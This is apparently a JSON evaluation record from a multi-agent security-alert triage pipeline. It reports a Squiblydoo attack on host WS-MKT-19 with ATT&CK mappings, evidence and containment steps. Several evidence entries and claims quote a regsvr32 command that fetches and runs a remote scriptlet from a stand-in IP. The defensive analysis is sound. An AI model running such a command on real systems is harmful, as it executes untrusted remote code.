@@ -1,0 +1,364 @@
+{
+ "alert_id": "HOLD2-05",
+ "model": "gemini-3.5-flash-lite",
+ "error": null,
+ "severity_policy": "v3",
+ "severity_ceiling": {
+  "level": "high",
+  "reason": "strongest behavior: lolbin_execution; no impact or hands-on activity shown"
+ },
+ "policy_clamped": false,
+ "report": {
+  "alert_id": "HOLD2-05",
+  "severity": "high",
+  "summary": "Alert HOLD2-05 on host WS-MKT-19 involves a JScript file executed via wscript.exe, which spawned regsvr32.exe to perform a 'Squiblydoo' attack. Regsvr32 executed with command line options referencing a remote scriptlet URL to download a payload from external IP address 198.51.100.77 over port 443.",
+  "claims": [
+   {
+    "text": "Alert HOLD2-05 was reported by EDR on host WS-MKT-19, indicating that a script file from Downloads launched a system utility.",
+    "evidence_ids": [
+     "AL-1",
+     "LN-1"
+    ]
+   },
+   {
+    "text": "A JScript file located in the user's Downloads folder was executed via wscript.exe, spawning regsvr32.exe under user CORP\\rsingh.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-5"
+    ]
+   },
+   {
+    "text": "regsvr32.exe executed the 'Squiblydoo' technique using the command line 'regsvr32.exe /s /n /u /i:https://198.51.100.77/r.sct scrobj.dll'.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-5"
+    ]
+   },
+   {
+    "text": "regsvr32.exe established an external HTTPS connection to 198.51.100.77 on port 443 to fetch the remote scriptlet.",
+    "evidence_ids": [
+     "LN-3",
+     "LN-5"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "TI-2"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1218.010",
+    "name": "Regsvr32",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-2",
+     "LN-5",
+     "TI-3"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-3",
+     "LN-5",
+     "TI-1"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-MKT-19 from the network to prevent further outbound connections and potential lateral movement.",
+   "Collect the initiating JScript file from the user's Downloads folder and any downloaded payload artifacts for static and dynamic analysis.",
+   "Perform a forensic triage of host WS-MKT-19 to identify the initial access vector and review user CORP\\rsingh's recent activity.",
+   "Search enterprise proxy and firewall logs for any additional connections to external IP address 198.51.100.77.",
+   "Tune EDR detection rules around wscript.exe spawning regsvr32.exe with remote scriptlet URLs."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-MKT-19: 'Script file from Downloads launched a system utility'. Description: 'A .js file was opened, then regsvr32 ran.'",
+    "tags": []
+   },
+   {
+    "id": "LN-1",
+    "source_agent": "log_network_analyst",
+    "tool": "get_activity_overview",
+    "summary": "Alert HOLD2-05 on host WS-MKT-19: 3 process events, 1 network connections, 0 DNS queries between 2026-11-10T14:00:00+00:00 and 2026-11-10T14:00:15+00:00",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4510 regsvr32.exe: regsvr32 loading a remote scriptlet (Squiblydoo); command line 'regsvr32.exe /s /n /u /i:https://198.51.100.77/r.sct scrobj.dll'",
+    "tags": [
+     "lolbin_execution"
+    ]
+   },
+   {
+    "id": "LN-5",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 4510 C:\\Windows\\System32\\regsvr32.exe started by C:\\Windows\\System32\\wscript.exe (pid 4500) as user CORP\\rsingh; command line 'regsvr32.exe /s /n /u /i:https://198.51.100.77/r.sct scrobj.dll'; 1 connections to 198.51.100.77:443",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 198.51.100.77:443 (no domain) x1 from pid [4510]",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1218.010 'Regsvr32' (tactics: stealth)",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "report_without_critic": {
+  "alert_id": "HOLD2-05",
+  "severity": "high",
+  "summary": "Alert HOLD2-05 on host WS-MKT-19 involves a JScript file executed via wscript.exe, which spawned regsvr32.exe to perform a 'Squiblydoo' attack. Regsvr32 executed with command line options referencing a remote scriptlet URL to download a payload from external IP address 198.51.100.77 over port 443.",
+  "claims": [
+   {
+    "text": "Alert HOLD2-05 was reported by EDR on host WS-MKT-19, indicating that a script file from Downloads launched a system utility.",
+    "evidence_ids": [
+     "AL-1",
+     "LN-1"
+    ]
+   },
+   {
+    "text": "A JScript file located in the user's Downloads folder was executed via wscript.exe, spawning regsvr32.exe under user CORP\\rsingh.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-5"
+    ]
+   },
+   {
+    "text": "regsvr32.exe executed the 'Squiblydoo' technique using the command line 'regsvr32.exe /s /n /u /i:https://198.51.100.77/r.sct scrobj.dll'.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-5"
+    ]
+   },
+   {
+    "text": "regsvr32.exe established an external HTTPS connection to 198.51.100.77 on port 443 to fetch the remote scriptlet.",
+    "evidence_ids": [
+     "LN-3",
+     "LN-5"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "TI-2"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1218.010",
+    "name": "Regsvr32",
+    "tactic": "stealth",
+    "evidence_ids": [
+     "LN-2",
+     "LN-5",
+     "TI-3"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-3",
+     "LN-5",
+     "TI-1"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-MKT-19 from the network to prevent further outbound connections and potential lateral movement.",
+   "Collect the initiating JScript file from the user's Downloads folder and any downloaded payload artifacts for static and dynamic analysis.",
+   "Perform a forensic triage of host WS-MKT-19 to identify the initial access vector and review user CORP\\rsingh's recent activity.",
+   "Search enterprise proxy and firewall logs for any additional connections to external IP address 198.51.100.77.",
+   "Tune EDR detection rules around wscript.exe spawning regsvr32.exe with remote scriptlet URLs."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-MKT-19: 'Script file from Downloads launched a system utility'. Description: 'A .js file was opened, then regsvr32 ran.'",
+    "tags": []
+   },
+   {
+    "id": "LN-1",
+    "source_agent": "log_network_analyst",
+    "tool": "get_activity_overview",
+    "summary": "Alert HOLD2-05 on host WS-MKT-19: 3 process events, 1 network connections, 0 DNS queries between 2026-11-10T14:00:00+00:00 and 2026-11-10T14:00:15+00:00",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4510 regsvr32.exe: regsvr32 loading a remote scriptlet (Squiblydoo); command line 'regsvr32.exe /s /n /u /i:https://198.51.100.77/r.sct scrobj.dll'",
+    "tags": [
+     "lolbin_execution"
+    ]
+   },
+   {
+    "id": "LN-5",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 4510 C:\\Windows\\System32\\regsvr32.exe started by C:\\Windows\\System32\\wscript.exe (pid 4500) as user CORP\\rsingh; command line 'regsvr32.exe /s /n /u /i:https://198.51.100.77/r.sct scrobj.dll'; 1 connections to 198.51.100.77:443",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 198.51.100.77:443 (no domain) x1 from pid [4510]",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1218.010 'Regsvr32' (tactics: stealth)",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "check_issues_v0": [],
+ "final_issues": [],
+ "review_log": [
+  {
+   "round": 0,
+   "critic_verdict": "approve",
+   "critic_issues": 0,
+   "check_issues": 0
+  }
+ ],
+ "delegations": [
+  {
+   "agent": "static_analyst",
+   "called": false,
+   "brief": "Skipped as no file is present in the alert."
+  },
+  {
+   "agent": "log_network_analyst",
+   "called": true,
+   "brief": "Examine process trees, command lines, and network connections for alert HOLD2-05."
+  },
+  {
+   "agent": "threat_intel_analyst",
+   "called": true,
+   "brief": "Map findings to MITRE ATT&CK techniques and check historical alerts."
+  }
+ ],
+ "ledger_ids": [
+  "AL-1",
+  "LN-1",
+  "LN-2",
+  "LN-3",
+  "LN-4",
+  "LN-5",
+  "TI-1",
+  "TI-2",
+  "TI-3"
+ ],
+ "totals": {
+  "model_calls": 11,
+  "api_calls": 11,
+  "cached_calls": 0,
+  "tool_calls": 21,
+  "input_tokens": 29684,
+  "output_tokens": 3101,
+  "thinking_tokens": 0,
+  "total_tokens": 32785,
+  "estimated_cost_usd": 0.016657699999999998,
+  "wall_time_s": 46.443,
+  "rate_limit_wait_s": 28.32,
+  "errors": 0,
+  "agents": [
+   "intake",
+   "supervisor",
+   "log_network_analyst",
+   "threat_intel_analyst",
+   "check_findings",
+   "report_writer",
+   "check_report",
+   "critic",
+   "route_after_critic",
+   "finalize"
+  ]
+ },
+ "cost": {
+  "reflection_calls": 1,
+  "reflection_tokens": 2044,
+  "calls_by_agent": {
+   "supervisor": 3,
+   "log_network_analyst": 3,
+   "threat_intel_analyst": 3,
+   "report_writer": 1,
+   "critic": 1
+  }
+ }
+}
